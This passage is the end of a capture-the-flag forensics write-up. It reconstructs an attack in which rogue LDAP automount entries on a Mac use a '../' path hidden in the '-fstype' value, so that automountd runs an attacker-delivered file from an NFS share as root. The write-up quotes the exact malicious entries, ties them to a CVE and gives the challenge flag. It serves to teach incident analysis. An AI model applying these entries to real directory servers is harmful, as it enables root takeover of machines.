+<p>The line is made of mount options, then a server and a path. <code>-fstype</code> tells the Mac's automount daemon, <code>automountd</code>, what kind of file system it's mounting. It uses that word to pick a helper program, so <code>-fstype=nfs</code> makes it run <code>/sbin/mount_nfs</code>. In the <code>s.pierce</code> entry the type is <code>nfs/../../../home/k.novak/p</code>, so the helper path becomes <code>/sbin/mount_nfs/../../../home/k.novak/p</code>. Each <code>../</code> climbs one folder up, out of <code>/sbin</code> and back to the root of the disk, and the path ends at <code>/home/k.novak/p</code>. That's the obvious path traversal, and the flag accepted the whole file system type value.</p>
+<div class="cart"><span class="tag">Deciphered</span><p><strong>So the answer is</strong> <code>nfs/../../../home/k.novak/p</code>.</p></div>
+<h3 id="the-automount-entry-used-for-execution">The Automount Entry Used for Execution</h3>
+<p>The two entries work as a pair. The <code>k.novak</code> entry mounts <code>/home/k.novak</code> from the attacker's server, <code>192.168.72.100:/export/c8x</code>, and the extra <code>dev</code> option makes the share more permissive than a normal home folder. That's how the attacker's file <code>p</code> ends up at <code>/home/k.novak/p</code> on the Mac.</p>
+<p>The <code>s.pierce</code> entry is the one that runs it. When anything touches <code>/home/s.pierce</code>, <code>automountd</code> reads that entry and launches what it thinks is the NFS helper, which is really the attacker's <code>p</code>. Since <code>automountd</code> runs as root, so does <code>p</code>. The <code>k.novak</code> entry only delivers the file, and <code>s.pierce</code> executes it. The flag wants the <code>automountKey</code>.</p>
+<div class="cart"><span class="tag">Deciphered</span><p><strong>So the answer is</strong> <code>s.pierce</code>.</p></div>
+<h3 id="the-cve">The CVE</h3>
+<p>The LDAP export alone can't name a CVE, so I searched for the technique instead. A search for an Apple Mac path traversal CVE turned up CVE-2026-84568, and the details match every clue in the challenge.</p>
+<p>Apple describes it as a path traversal bug where an attacker who controls a network directory server can run code with root privileges (<a href="https://app.opencve.io/cve/CVE-2026-84568">OpenCVE</a>). It comes from macOS not properly cleaning up file system paths it gets from directory services like LDAP or Open Directory, so <code>../</code> sequences can escape the folder they're meant to stay in. Apple fixed it in September 2026, in macOS Sequoia 15.8, macOS Tahoe 26.7 and macOS Golden Gate 27.</p>
+<p>That lines up with this attack on each point. The evil values came from Haldenbrook's LDAP server, the payload is a <code>../</code> path inside an automount entry, and <code>automountd</code> runs as root. The mention of LDAP in the vulnerability details was quite promising.</p>
+<div class="cart"><span class="tag">Deciphered</span><p><strong>So the answer is</strong> <code>CVE-2026-84568</code>.</p></div>
+<h3 id="the-flag">The Flag</h3>
+<p>By now I had every piece. The name came from <code>modifiersName</code>, the key from <code>automountKey</code>, the timestamp from <code>createTimestamp</code> and the path from the <code>automountInformation</code> line, and only the CVE needed a search. My first try used just <code>../../../home/k.novak/p</code> as the payload and was rejected, but the full file system type value worked. After putting all five together, we get the flag.</p>
+<pre class="flag"><code class="language-text">nite{m.ortiz_s.pierce_CVE-2026-84568_20261127083000Z_nfs/../../../home/k.novak/p}
+</code></pre>
+</section><section><h2 id="attack-chain-summary">Attack Chain Summary</h2><div class="orn"><span class="hg">𓂀</span></div>
+<p>With every answer in place, the whole attack fits together.</p>
+<pre><code class="language-text">uid=m.ortiz, a normal staff account
+└── writes two entries to auto_home at 20261127083000Z
+    ├── k.novak   -fstype=nfs,dev   192.168.72.100:/export/c8x
+    │   └── the attacker's share puts the file p at /home/k.novak/p
+    └── s.pierce  -fstype=nfs/../../../home/k.novak/p
+        └── automountd (root) runs /home/k.novak/p instead of mount_nfs
+            └── CVE-2026-84568, code execution as root on Jonathan's Mac
+</code></pre>
+<ol>
+<li>The staff account <code>m.ortiz</code> writes two new entries into the company's <code>auto_home</code> automount map.</li>
+<li>The <code>k.novak</code> entry mounts a home folder from the attacker's server, <code>192.168.72.100</code>, which delivers the file <code>p</code>.</li>
+<li>The <code>s.pierce</code> entry hides a <code>../</code> path inside its file system type, pointing at that file.</li>
+<li>When the Mac mounts <code>s.pierce</code>, <code>automountd</code> runs <code>p</code> as root, which is CVE-2026-84568 in action, and that's how Jonathan's Mac got taken over.</li>
+</ol></section>
+</main>
+<footer><span class="hg" aria-hidden="true">𓋹 𓂀 𓋹</span><p>ugitugi · Rosetta, niteCTF DFIR writeup · <a href="/">back home</a></p></footer>
+<script>
+{
+for(const pre of document.querySelectorAll('pre')){
+  const b=document.createElement('button');b.className='copy';b.type='button';b.textContent='Copy';
+  b.addEventListener('click',async()=>{try{await navigator.clipboard.writeText(pre.querySelector('code').innerText);b.textContent='Copied'}catch(e){b.textContent='Select and copy'}setTimeout(()=>b.textContent='Copy',1600)});
+  pre.appendChild(b);
+}
+const g=document.getElementById('greek'),final=g.textContent,glyphs='𓂀𓋹𓆣𓁹𓃭𓅓𓊖𓇳𓂋𓈖𓋴𓄿𓆑𓎛𓍯';
+const still=window.matchMedia('(prefers-reduced-motion: reduce)').matches;
+if(!still){
+  let n=0;const total=final.length;
+  const tick=()=>{
+    n+=1;let s='';
+    for(let i=0;i<total;i++){
+      const ch=final[i];
+      if(i<n||ch===' '||ch==='·')s+=ch;else s+=glyphs[(i*7+n)%glyphs.length];
+    }
+    g.textContent=s;
+    if(n<total)setTimeout(tick,45);
+  };
+  g.textContent='';setTimeout(tick,600);
+}
+}
+</script>
+</body></html>
+{% endraw %}
